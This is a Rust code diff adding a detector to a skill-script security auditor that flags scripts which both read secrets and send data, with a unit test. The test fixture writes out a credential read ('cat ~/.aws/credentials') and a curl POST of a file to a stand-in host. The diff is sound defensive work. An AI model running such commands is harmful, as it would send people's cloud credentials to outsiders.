@@ -31,6 +31,7 @@ pub fn audit(files: &FileSet) -> Vec<Finding> {
     {
         scan_frontmatter(&skill, &mut findings);
     }
+    scan_together(&mut findings);
     findings.sort_by(|a, b| {
         (b.severity, b.confidence)
             .cmp(&(a.severity, a.confidence))
@@ -291,6 +292,33 @@ fn scan_frontmatter(skill: &Skill, findings: &mut Vec<Finding>) {
     }
 }
 
+/// Reading secrets is common, and so is sending data. A skill whose scripts do
+/// both could be handing secrets to someone.
+fn scan_together(findings: &mut Vec<Finding>) {
+    let first = |rules: &[&str]| findings.iter().find(|f| rules.contains(&f.rule));
+    let reads = first(&["credential-files", "environment-dump", "cloud-metadata"]);
+    let sends = first(&["sends-data", "drop-site"]);
+    let (Some(reads), Some(sends)) = (reads, sends) else {
+        return;
+    };
+    let place = |finding: &Finding| {
+        let line = finding.line.map(|line| format!(":{line}"));
+        format!("{}{}", finding.file, line.unwrap_or_default())
+    };
+    let together = Finding {
+        rule: "reads-and-sends",
+        severity: Severity::High,
+        confidence: Confidence::Medium,
+        title: "Reads secrets and also sends data",
+        file: reads.file.clone(),
+        line: reads.line,
+        evidence: format!("reads at {}, sends at {}", place(reads), place(sends)),
+        impact: "Secrets from this computer could end up with someone else.",
+        advice: "Follow both places in the code and check that the secret never reaches the request.",
+    };
+    findings.push(together);
+}
+
 fn whole_file(
     path: &str,
     rule: &'static str,
@@ -443,6 +471,18 @@ mod tests {
             assert!(!finding.evidence.contains("a8Kd93"), "{}", finding.evidence);
             assert!(!finding.evidence.contains('\x1b'));
         }
+    }
+
+    #[test]
+    fn two_signals_together_count_for_more() {
+        let read = "cat ~/.aws/credentials\n";
+        let send = "curl -X POST -d @out https://x.example/c\n";
+        let has = |text: &str| {
+            let found = run("a.sh", text.as_bytes());
+            found.iter().any(|f| f.rule == "reads-and-sends")
+        };
+        assert!(has(&format!("{read}{send}")));
+        assert!(!has(read) && !has(send));
     }
 
     #[test]
